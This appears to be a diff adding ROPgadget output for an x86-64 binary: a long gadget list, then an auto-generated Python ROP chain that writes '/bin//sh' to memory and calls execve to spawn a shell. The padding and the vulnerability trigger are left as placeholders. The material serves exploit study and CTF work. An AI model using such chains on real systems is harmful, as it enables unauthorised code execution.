+0x00000000004023b2 : or bh, byte ptr [rsi] ; add byte ptr [rax], al ; push 0x38 ; jmp 0x402020
+0x00000000004020b7 : or byte ptr [rax], al ; add byte ptr [rax], al ; jmp 0x402020
+0x000000000040351d : or byte ptr [rbx + 0x5d], bl ; ret
+0x00000000004020c7 : or dword ptr [rax], eax ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004020e7 : or eax, dword ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004031c7 : out 0x4c, al ; sub esi, dword ptr [rbp - 0x48] ; mov r13d, ebx ; jmp 0x4031e8
+0x00000000004027cb : out 0xe8, eax ; iretd
+0x00000000004037fd : outsd dx, dword ptr [rsi] ; jmp 0x4037ff
+0x0000000000402c28 : pop r12 ; pop r13 ; pop r14 ; pop r15 ; pop rbp ; ret
+0x000000000040281b : pop r12 ; pop r14 ; pop r15 ; pop rbp ; ret
+0x0000000000402c2a : pop r13 ; pop r14 ; pop r15 ; pop rbp ; ret
+0x000000000040281d : pop r14 ; pop r15 ; pop rbp ; ret
+0x0000000000402598 : pop r14 ; pop rbp ; ret
+0x000000000040281f : pop r15 ; pop rbp ; ret
+0x0000000000403539 : pop rax ; ret
+0x0000000000402c2b : pop rbp ; pop r14 ; pop r15 ; pop rbp ; ret
+0x0000000000402553 : pop rbp ; ret
+0x000000000040281a : pop rbx ; pop r12 ; pop r14 ; pop r15 ; pop rbp ; ret
+0x00000000004034eb : pop rbx ; pop r14 ; pop r15 ; pop rbp ; ret
+0x0000000000402597 : pop rbx ; pop r14 ; pop rbp ; ret
+0x000000000040351e : pop rbx ; pop rbp ; ret
+0x0000000000402820 : pop rdi ; pop rbp ; ret
+0x0000000000402312 : pop rdx ; add byte ptr ds:[rax], al ; push 0x2e ; jmp 0x402020
+0x0000000000403538 : pop rdx ; pop rax ; ret
+0x000000000040281e : pop rsi ; pop r15 ; pop rbp ; ret
+0x0000000000402599 : pop rsi ; pop rbp ; ret
+0x0000000000402c29 : pop rsp ; pop r13 ; pop r14 ; pop r15 ; pop rbp ; ret
+0x000000000040281c : pop rsp ; pop r14 ; pop r15 ; pop rbp ; ret
+0x0000000000402036 : push 0 ; jmp 0x402020
+0x0000000000402136 : push 0x10 ; jmp 0x402020
+0x0000000000402146 : push 0x11 ; jmp 0x402020
+0x0000000000402156 : push 0x12 ; jmp 0x402020
+0x0000000000402166 : push 0x13 ; jmp 0x402020
+0x0000000000402176 : push 0x14 ; jmp 0x402020
+0x0000000000402186 : push 0x15 ; jmp 0x402020
+0x0000000000402196 : push 0x16 ; jmp 0x402020
+0x00000000004021a6 : push 0x17 ; jmp 0x402020
+0x00000000004021b6 : push 0x18 ; jmp 0x402020
+0x00000000004021c6 : push 0x19 ; jmp 0x402020
+0x00000000004021d6 : push 0x1a ; jmp 0x402020
+0x00000000004021e6 : push 0x1b ; jmp 0x402020
+0x00000000004021f6 : push 0x1c ; jmp 0x402020
+0x0000000000402206 : push 0x1d ; jmp 0x402020
+0x0000000000402216 : push 0x1e ; jmp 0x402020
+0x0000000000402226 : push 0x1f ; jmp 0x402020
+0x0000000000402236 : push 0x20 ; jmp 0x402020
+0x0000000000402246 : push 0x21 ; jmp 0x402020
+0x0000000000402256 : push 0x22 ; jmp 0x402020
+0x0000000000402266 : push 0x23 ; jmp 0x402020
+0x0000000000402276 : push 0x24 ; jmp 0x402020
+0x0000000000402286 : push 0x25 ; jmp 0x402020
+0x0000000000402296 : push 0x26 ; jmp 0x402020
+0x00000000004022a6 : push 0x27 ; jmp 0x402020
+0x00000000004022b6 : push 0x28 ; jmp 0x402020
+0x00000000004022c6 : push 0x29 ; jmp 0x402020
+0x00000000004022d6 : push 0x2a ; jmp 0x402020
+0x00000000004022e6 : push 0x2b ; jmp 0x402020
+0x00000000004022f6 : push 0x2c ; jmp 0x402020
+0x0000000000402306 : push 0x2d ; jmp 0x402020
+0x0000000000402316 : push 0x2e ; jmp 0x402020
+0x0000000000402326 : push 0x2f ; jmp 0x402020
+0x0000000000402336 : push 0x30 ; jmp 0x402020
+0x0000000000402346 : push 0x31 ; jmp 0x402020
+0x0000000000402356 : push 0x32 ; jmp 0x402020
+0x0000000000402366 : push 0x33 ; jmp 0x402020
+0x0000000000402376 : push 0x34 ; jmp 0x402020
+0x0000000000402386 : push 0x35 ; jmp 0x402020
+0x0000000000402396 : push 0x36 ; jmp 0x402020
+0x00000000004023a6 : push 0x37 ; jmp 0x402020
+0x00000000004023b6 : push 0x38 ; jmp 0x402020
+0x00000000004023c6 : push 0x39 ; jmp 0x402020
+0x00000000004023d6 : push 0x3a ; jmp 0x402020
+0x00000000004023e6 : push 0x3b ; jmp 0x402020
+0x00000000004023f6 : push 0x3c ; jmp 0x402020
+0x0000000000402406 : push 0x3d ; jmp 0x402020
+0x00000000004022f2 : push 0x3e ; add byte ptr [rax], al ; push 0x2c ; jmp 0x402020
+0x0000000000402416 : push 0x3e ; jmp 0x402020
+0x00000000004020f2 : push 0x3f ; add byte ptr [rax], al ; push 0xc ; jmp 0x402020
+0x0000000000402426 : push 0x3f ; jmp 0x402020
+0x0000000000402436 : push 0x40 ; jmp 0x402020
+0x0000000000402446 : push 0x41 ; jmp 0x402020
+0x0000000000402456 : push 0x42 ; jmp 0x402020
+0x0000000000402466 : push 0x43 ; jmp 0x402020
+0x00000000004020d6 : push 0xa ; jmp 0x402020
+0x00000000004020e6 : push 0xb ; jmp 0x402020
+0x00000000004020f6 : push 0xc ; jmp 0x402020
+0x0000000000402106 : push 0xd ; jmp 0x402020
+0x0000000000402116 : push 0xe ; jmp 0x402020
+0x0000000000402126 : push 0xf ; jmp 0x402020
+0x0000000000402046 : push 1 ; jmp 0x402020
+0x0000000000402056 : push 2 ; jmp 0x402020
+0x0000000000402066 : push 3 ; jmp 0x402020
+0x0000000000402076 : push 4 ; jmp 0x402020
+0x0000000000402086 : push 5 ; jmp 0x402020
+0x0000000000402096 : push 6 ; jmp 0x402020
+0x00000000004020a6 : push 7 ; jmp 0x402020
+0x00000000004020b6 : push 8 ; jmp 0x402020
+0x00000000004020c6 : push 9 ; jmp 0x402020
+0x00000000004030be : push qword ptr [rbp + 0x14] ; jmp 0x4030ec
+0x0000000000402f18 : push qword ptr [rbx + rdx + 0x49] ; add dword ptr [rbp], eax ; jmp 0x402f39
+0x0000000000403517 : push qword ptr [rcx] ; ror byte ptr [rax - 0x7d], 0xc4 ; or byte ptr [rbx + 0x5d], bl ; ret
+0x0000000000402cf9 : push rax ; pop rbp ; ret
+0x0000000000403530 : push rbp ; mov rbp, rsp ; mov qword ptr [rdx], rax ; ret
+0x0000000000402322 : push rdx ; add byte ptr ds:[rax], al ; push 0x2f ; jmp 0x402020
+0x0000000000402d55 : push rdx ; xor edi, edi ; xor r13d, r13d ; jmp 0x402d6f
+0x0000000000402016 : ret
+0x0000000000403546 : ret 0x3148
+0x0000000000402442 : ret 0x3d
+0x0000000000402242 : ret 0x3e
+0x0000000000402042 : ret 0x3f
+0x00000000004031ff : ret 0x7d8b
+0x0000000000403304 : ret 0x8948
+0x000000000040279d : retf
+0x0000000000403301 : retf 0x2948
+0x0000000000402432 : retf 0x3d
+0x0000000000402232 : retf 0x3e
+0x0000000000402022 : retf 0x3f
+0x0000000000403549 : rol bl, 0x48 ; inc eax ; ret
+0x000000000040354d : rol bl, 0x5d ; ret
+0x0000000000402da2 : rol dword ptr [rbp + 0x31], 0xf6 ; jmp 0x402db0
+0x0000000000403519 : ror byte ptr [rax - 0x7d], 0xc4 ; or byte ptr [rbx + 0x5d], bl ; ret
+0x0000000000402a16 : ror byte ptr [rdi], 0x84 ; iretd
+0x000000000040200d : sal byte ptr [rdx + rax - 1], 0xd0 ; add rsp, 8 ; ret
+0x0000000000402222 : sar byte ptr [rsi], cl ; add byte ptr [rax], al ; push 0x1f ; jmp 0x402020
+0x00000000004021f7 : sbb al, 0 ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004021d7 : sbb al, byte ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000402192 : sbb bh, byte ptr [rdi] ; add byte ptr [rax], al ; push 0x16 ; jmp 0x402020
+0x0000000000402392 : sbb bh, byte ptr [rsi] ; add byte ptr [rax], al ; push 0x36 ; jmp 0x402020
+0x00000000004021b7 : sbb byte ptr [rax], al ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004021c7 : sbb dword ptr [rax], eax ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004021e7 : sbb eax, dword ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000403566 : shl byte ptr [rdi], 0 ; add byte ptr [rax], al ; syscall
+0x00000000004037fb : shr al, 0x6f ; jmp 0x4037ff
+0x00000000004036af : shr al, 0x8b ; jmp 0x460036b6
+0x00000000004035fd : shr al, cl ; insd dword ptr [rdi], dx ; jmp 0x403601
+0x0000000000402272 : stosb byte ptr [rdi], al ; add byte ptr ds:[rax], al ; push 0x24 ; jmp 0x402020
+0x00000000004035a2 : stosb byte ptr [rdi], al ; jmp 0x4035a4
+0x000000000040359e : sub al, 0 ; add al, ch ; stosb byte ptr [rdi], al ; jmp 0x4035a4
+0x00000000004022f7 : sub al, 0 ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004022d7 : sub al, byte ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000402172 : sub bh, byte ptr [rdi] ; add byte ptr [rax], al ; push 0x14 ; jmp 0x402020
+0x0000000000402372 : sub bh, byte ptr [rsi] ; add byte ptr [rax], al ; push 0x34 ; jmp 0x402020
+0x00000000004022b7 : sub byte ptr [rax], al ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004022c7 : sub dword ptr [rax], eax ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004022e7 : sub eax, dword ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004031c9 : sub esi, dword ptr [rbp - 0x48] ; mov r13d, ebx ; jmp 0x4031e8
+0x0000000000403821 : sub esp, 8 ; add rsp, 8 ; ret
+0x00000000004031c8 : sub r14, qword ptr [rbp - 0x48] ; mov r13d, ebx ; jmp 0x4031e8
+0x0000000000403820 : sub rsp, 8 ; add rsp, 8 ; ret
+0x000000000040356b : syscall
+0x000000000040374d : test al, 0x4c ; lea edi, [rbp - 0x2c] ; lea r12, [rbp - 0x38] ; jmp 0x40376a
+0x000000000040200c : test eax, eax ; je 0x402012 ; call rax
+0x00000000004024cb : test eax, eax ; je 0x4024d8 ; jmp rax
+0x000000000040250c : test eax, eax ; je 0x402518 ; jmp rax
+0x000000000040200b : test rax, rax ; je 0x402012 ; call rax
+0x00000000004024ca : test rax, rax ; je 0x4024d8 ; jmp rax
+0x000000000040250b : test rax, rax ; je 0x402518 ; jmp rax
+0x00000000004022a2 : xchg edx, eax ; add byte ptr ds:[rax], al ; push 0x27 ; jmp 0x402020
+0x0000000000402377 : xor al, 0 ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000402357 : xor al, byte ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000402162 : xor bh, byte ptr [rdi] ; add byte ptr [rax], al ; push 0x13 ; jmp 0x402020
+0x0000000000402362 : xor bh, byte ptr [rsi] ; add byte ptr [rax], al ; push 0x33 ; jmp 0x402020
+0x0000000000402337 : xor byte ptr [rax], al ; add byte ptr [rax], al ; jmp 0x402020
+0x00000000004035f8 : xor byte ptr [rdx + 0x40], ah ; add byte ptr [rcx], dh ; shr al, cl ; insd dword ptr [rdi], dx ; jmp 0x403601
+0x0000000000402347 : xor dword ptr [rax], eax ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000402367 : xor eax, dword ptr [rax] ; add byte ptr [rax], al ; jmp 0x402020
+0x0000000000403518 : xor eax, eax ; add rsp, 8 ; pop rbx ; pop rbp ; ret
+0x0000000000403548 : xor eax, eax ; ret
+0x0000000000402d59 : xor ebp, ebp ; jmp 0x402d6f
+0x0000000000402d56 : xor edi, edi ; xor r13d, r13d ; jmp 0x402d6f
+0x0000000000402da4 : xor esi, esi ; jmp 0x402db0
+0x0000000000402bf7 : xor esp, esp ; jmp 0x402c01
+0x0000000000402bf2 : xor esp, esp ; jmp 0x402c0f
+0x0000000000402bed : xor esp, esp ; jmp 0x402c20
+0x0000000000402bf6 : xor r12d, r12d ; jmp 0x402c01
+0x0000000000402bf1 : xor r12d, r12d ; jmp 0x402c0f
+0x0000000000402bec : xor r12d, r12d ; jmp 0x402c20
+0x0000000000402d58 : xor r13d, r13d ; jmp 0x402d6f
+0x0000000000402da3 : xor r14d, r14d ; jmp 0x402db0
+0x0000000000403547 : xor rax, rax ; ret
+
+Unique gadgets found: 546
+
+ROP chain generation
+===========================================================
+
+- Step 1 -- Write-what-where gadgets
+
+	[+] Gadget found: 0x403534 mov qword ptr [rdx], rax ; ret
+	[+] Gadget found: 0x403538 pop rdx ; pop rax ; ret
+	[+] Gadget found: 0x403539 pop rax ; ret
+	[+] Gadget found: 0x403547 xor rax, rax ; ret
+
+- Step 2 -- Init syscall number gadgets
+
+	[+] Gadget found: 0x403547 xor rax, rax ; ret
+	[+] Gadget found: 0x40354b inc rax ; ret
+	[+] Gadget found: 0x40354c inc eax ; ret
+
+- Step 3 -- Init syscall arguments gadgets
+
+	[+] Gadget found: 0x402820 pop rdi ; pop rbp ; ret
+	[+] Gadget found: 0x402599 pop rsi ; pop rbp ; ret
+	[+] Gadget found: 0x403538 pop rdx ; pop rax ; ret
+
+- Step 4 -- Syscall gadget
+
+	[+] Gadget found: 0x40356b syscall
+
+- Step 5 -- Build the ROP chain
+
+#!/usr/bin/env python3
+# execve generated by ROPgadget
+
+from struct import pack
+
+# Padding goes here
+p = b''
+
+p += pack('<Q', 0x0000000000403538) # pop rdx ; pop rax ; ret
+p += pack('<Q', 0x0000000000406220) # @ .data
+	p += pack('<Q', 0x4141414141414141) # padding
+p += pack('<Q', 0x0000000000403539) # pop rax ; ret
+p += b'/bin//sh'
+p += pack('<Q', 0x0000000000403534) # mov qword ptr [rdx], rax ; ret
+p += pack('<Q', 0x0000000000403538) # pop rdx ; pop rax ; ret
+p += pack('<Q', 0x0000000000406228) # @ .data + 8
+	p += pack('<Q', 0x4141414141414141) # padding
+p += pack('<Q', 0x0000000000403547) # xor rax, rax ; ret
+p += pack('<Q', 0x0000000000403534) # mov qword ptr [rdx], rax ; ret
+p += pack('<Q', 0x0000000000402820) # pop rdi ; pop rbp ; ret
+p += pack('<Q', 0x0000000000406220) # @ .data
+	p += pack('<Q', 0x4141414141414141) # padding
+p += pack('<Q', 0x0000000000402599) # pop rsi ; pop rbp ; ret
+p += pack('<Q', 0x0000000000406228) # @ .data + 8
+	p += pack('<Q', 0x4141414141414141) # padding
+p += pack('<Q', 0x0000000000403538) # pop rdx ; pop rax ; ret
+p += pack('<Q', 0x0000000000406228) # @ .data + 8
+	p += pack('<Q', 0x4141414141414141) # padding
+p += pack('<Q', 0x0000000000403547) # xor rax, rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040354b) # inc rax ; ret
+p += pack('<Q', 0x000000000040356b) # syscall
